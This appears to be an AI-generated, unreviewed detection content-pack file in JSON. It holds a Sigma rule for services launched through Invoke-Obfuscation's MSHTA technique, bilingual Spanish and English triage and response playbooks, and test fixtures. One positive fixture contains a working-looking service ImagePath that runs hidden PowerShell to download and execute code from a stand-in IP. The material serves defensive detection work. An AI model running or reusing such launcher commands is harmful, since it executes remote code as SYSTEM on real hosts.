@@ -1,0 +1,138 @@
+{
+  "rule": {
+    "id": "7e9c7999-0f9b-4d4a-a6ed-af6d553d4af4",
+    "title": "Invoke-Obfuscation Via Use MSHTA - System",
+    "level": "high",
+    "status": "test",
+    "author": "Nikita Nazarov, oscd.community",
+    "path": "windows/builtin/system/service_control_manager/win_system_invoke_obfuscation_via_use_mshta_services.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/builtin/system/service_control_manager/win_system_invoke_obfuscation_via_use_mshta_services.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1027",
+      "T1059.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se instaló un nuevo servicio de Windows cuyo ImagePath ejecuta mshta con un script en línea 'vbscript:CreateObject'. Coincide con el lanzador MSHTA de Invoke-Obfuscation y suele indicar un servicio malicioso que ejecuta PowerShell ofuscado.",
+      "what_it_detects": "Evento 7045 del registro System, proveedor Service Control Manager, donde ImagePath contiene 'mshta' y 'vbscript:createobject' (sin distinguir mayúsculas). Es el patrón que genera el lanzador 'Use MSHTA' de Invoke-Obfuscation, normalmente invocando powershell mediante WScript.Shell.",
+      "why_it_matters": "Crear servicios con este payload da ejecución como SYSTEM, a menudo remota, al estilo de PsExec en movimiento lateral. El comando se ofusca para evadir defensas (T1027) y ejecuta PowerShell (T1059.001).",
+      "triage_steps": [
+        "Lea el ImagePath completo; decodifique el VBScript y el PowerShell embebidos para identificar URLs, IPs, comandos codificados o archivos descargados.",
+        "Revise ServiceName, AccountName y StartType del evento 7045; nombres aleatorios y cuenta LocalSystem son típicos de herramientas de ejecución remota.",
+        "Busque en el registro Security del host, +/- 15 minutos, eventos 4624 tipo 3 y 4697 para identificar la IP de origen y el usuario creador.",
+        "Revise telemetría de procesos: services.exe iniciando mshta.exe, luego powershell.exe, y sus conexiones de red.",
+        "Busque el mismo ImagePath o nombre de servicio en otros hosts y alertas previas de la misma cuenta o IP de origen.",
+        "Verifique actividad posterior: tareas programadas, claves Run, volcado de credenciales o servicios adicionales."
+      ],
+      "false_positives": [
+        "No se conoce software legítimo que instale servicios con mshta y vbscript:CreateObject en línea; la regla indica falsos positivos desconocidos.",
+        "Ejercicios autorizados de red team o pentest con Invoke-Obfuscation o frameworks similares; confirme con el alcance acordado."
+      ],
+      "response_steps": [
+        "Confirme la actividad maliciosa revisando el payload decodificado y descartando una prueba autorizada.",
+        "Aísle el host y deshabilite o restablezca la cuenta que creó el servicio.",
+        "Detenga y elimine el servicio tras preservar el evento, la clave de registro y la memoria como evidencia.",
+        "Bloquee dominios e IPs de C2 identificados y busque los mismos artefactos en toda la flota.",
+        "Restablezca credenciales expuestas en el host y restaure a un estado confiable si hay persistencia."
+      ],
+      "severity_rationale": "El nivel alto es adecuado porque crear un servicio que ejecuta VBScript ofuscado con mshta prácticamente no tiene uso legítimo e indica ejecución maliciosa como SYSTEM."
+    },
+    "en": {
+      "summary": "A new Windows service was installed whose ImagePath launches mshta with an inline 'vbscript:CreateObject' script. This matches Invoke-Obfuscation's MSHTA launcher and usually means a malicious service was used to run obfuscated PowerShell.",
+      "what_it_detects": "System log Event ID 7045 from Service Control Manager where ImagePath contains both 'mshta' and 'vbscript:createobject' (case-insensitive). This is the pattern Invoke-Obfuscation's 'Use MSHTA' launcher produces, typically wrapping a WScript.Shell call to powershell.",
+      "why_it_matters": "Attackers who create services with this payload get SYSTEM-level code execution, often remotely, as in PsExec-style lateral movement. The command is obfuscated to evade defenses (T1027) and runs PowerShell (T1059.001).",
+      "triage_steps": [
+        "Read the full ImagePath; decode or deobfuscate the embedded VBScript and PowerShell to find URLs, IPs, encoded commands or dropped files.",
+        "Note ServiceName, AccountName and StartType in event 7045; random service names and LocalSystem accounts are typical of remote execution tools.",
+        "Check Security logs on the host within +/- 15 minutes for 4624 logon type 3 and 4697 events to identify the source IP and user that created the service.",
+        "Pivot to process telemetry: services.exe spawning mshta.exe, then powershell.exe children, and their network connections.",
+        "Look for the same ImagePath or service name on other hosts, and for earlier alerts tied to the same source account or IP.",
+        "Check for follow-on activity: new scheduled tasks, Run keys, credential dumping, or additional services."
+      ],
+      "false_positives": [
+        "No known legitimate software installs services with mshta and inline vbscript:CreateObject; the rule lists false positives as unknown.",
+        "Authorized red team or penetration tests using Invoke-Obfuscation or similar frameworks; confirm with the engagement scope."
+      ],
+      "response_steps": [
+        "Confirm maliciousness by reviewing the decoded payload and checking for an authorized test.",
+        "Isolate the host and disable or reset the account that created the service.",
+        "Stop and delete the malicious service after preserving the event, registry key and memory evidence.",
+        "Block identified C2 domains/IPs and hunt for the same artifacts across the fleet.",
+        "Reset credentials exposed on the host and restore from known-good state if persistence is found."
+      ],
+      "severity_rationale": "High fits because service creation running obfuscated mshta VBScript has essentially no legitimate use and indicates SYSTEM-level malicious execution."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Service installed via remote execution with Invoke-Obfuscation MSHTA launcher running PowerShell",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "xKqTzPb",
+          "ImagePath": "C:\\Windows\\System32\\mshta.exe vbscript:CreateObject(\"Wscript.Shell\").Run(\"powershell -nop -w hidden -c iex(New-Object Net.WebClient).DownloadString('http://203.0.113.15/a')\",0)(window.close)",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "Mixed-case variant without full path still matches case-insensitively",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "SRV-FILE-02",
+          "ServiceName": "UpdSvc",
+          "ImagePath": "cmd /c MSHTA VBScript:CreateObject(\"WScript.Shell\").Run(\"powershell -enc SQBFAFgA\",0,true)(window.close)",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate service install with normal executable path",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "ExampleUpdater",
+          "ImagePath": "\"C:\\Program Files\\Example\\updater.exe\" /service",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "Service referencing mshta with an .hta file but no vbscript:createobject inline script",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "WS-0077",
+          "ServiceName": "KioskUI",
+          "ImagePath": "C:\\Windows\\System32\\mshta.exe C:\\Kiosk\\start.hta",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
